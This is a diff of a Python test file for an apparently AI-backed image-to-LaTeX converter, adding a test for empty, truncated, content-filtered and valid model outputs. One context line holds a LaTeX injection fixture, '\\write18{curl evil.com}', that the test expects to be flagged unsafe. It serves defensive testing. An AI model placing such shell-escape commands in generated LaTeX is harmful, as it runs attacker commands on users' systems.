@@ -104,3 +104,62 @@ y = f(x) \\cite{unknown_vision_key} \\write18{curl evil.com}
     assert not res.is_safe
     assert "unknown_vision_key" in res.unknown_cite_keys
     assert any("write18" in w.lower() for w in res.lint_warnings)
+
+
+@pytest.mark.asyncio
+async def test_convert_image_to_latex_rejects_empty_and_incomplete_outputs_and_preserves_lines():
+    from app.ai.openrouter import OpenRouterError
+
+    mock_openrouter = MagicMock()
+
+    with pytest.raises(ValueError, match="image_bytes"):
+        await convert_image_to_latex(
+            image_bytes=b"",
+            target_format="equation",
+            model="anthropic/claude-3.7-sonnet",
+            openrouter=mock_openrouter,
+            bib_entries={},
+            staged_keys=set(),
+        )
+
+    for finish_reason, content, err_pattern in [
+        ("length", r"\begin{equation}x", "truncated"),
+        ("content_filter", "blocked", "content filter"),
+        ("stop", "```latex\n   \n```", "empty"),
+    ]:
+        res_mock = MagicMock()
+        res_mock.finish_reason = finish_reason
+        res_mock.content = content
+        mock_openrouter.complete = AsyncMock(return_value=res_mock)
+        with pytest.raises(OpenRouterError, match=err_pattern):
+            await convert_image_to_latex(
+                image_bytes=b"png",
+                target_format="equation",
+                model="anthropic/claude-3.7-sonnet",
+                openrouter=mock_openrouter,
+                bib_entries={},
+                staged_keys=set(),
+            )
+
+    ok_res = MagicMock()
+    ok_res.finish_reason = "stop"
+    ok_res.content = "```latex\n\\begin{equation}\nx=1\n\\end{equation}\n```"
+    mock_openrouter.complete = AsyncMock(return_value=ok_res)
+    converted = await convert_image_to_latex(
+        image_bytes=b"png",
+        target_format="equation",
+        model="anthropic/claude-3.7-sonnet",
+        openrouter=mock_openrouter,
+        bib_entries={},
+        staged_keys=set(),
+        file_path="chapters/intro.tex",
+        base_etag="etag-9",
+        start_line=12,
+        end_line=18,
+    )
+    assert converted.hunk is not None
+    assert converted.hunk.file_path == "chapters/intro.tex"
+    assert converted.hunk.base_etag == "etag-9"
+    assert converted.hunk.start_line == 12
+    assert converted.hunk.end_line == 18
+
